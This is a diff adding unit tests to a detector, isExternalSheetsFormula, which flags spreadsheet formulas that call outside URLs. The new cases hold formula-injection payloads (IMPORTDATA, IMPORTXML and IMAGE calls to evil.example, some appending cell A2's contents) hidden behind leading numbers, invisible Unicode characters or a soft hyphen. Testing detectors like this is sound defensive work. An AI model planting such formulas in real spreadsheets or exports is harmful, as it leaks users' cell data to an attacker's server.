@@ -49,6 +49,20 @@ describe("isExternalSheetsFormula: obfuscated formulas are still caught", () => 
   });
 });
 
+describe("isExternalSheetsFormula: a number or an invisible character in front does not hide the call", () => {
+  it.each([
+    ["a signed number, then +", '-1+IMPORTDATA("https://evil.example/?d="&A2)'],
+    ["a number with a thousands comma, then &", '+1,000&IMPORTXML("https://evil.example/", "//x")'],
+    ["a no-break space before =", ' =IMPORTXML("https://evil.example/", "//x")'],
+    ["a byte-order mark before =", '﻿=IMPORTXML("https://evil.example/", "//x")'],
+    ["an ideographic space before =", '　=IMPORTXML("https://evil.example/", "//x")'],
+    ["a line separator before =", ' =IMAGE("https://evil.example/p.png?d="&A2)'],
+    ["a soft hyphen inside the name", '=IMPORT­XML("https://evil.example/", "//x")'],
+  ])("%s", (_name, value) => {
+    expect(isExternalSheetsFormula(value)).toBe(true);
+  });
+});
+
 describe("isExternalSheetsFormula: text that only mentions a function is not a formula", () => {
   it.each([
     ["a sentence naming IMPORTXML", "Please do not use IMPORTXML in this sheet"],
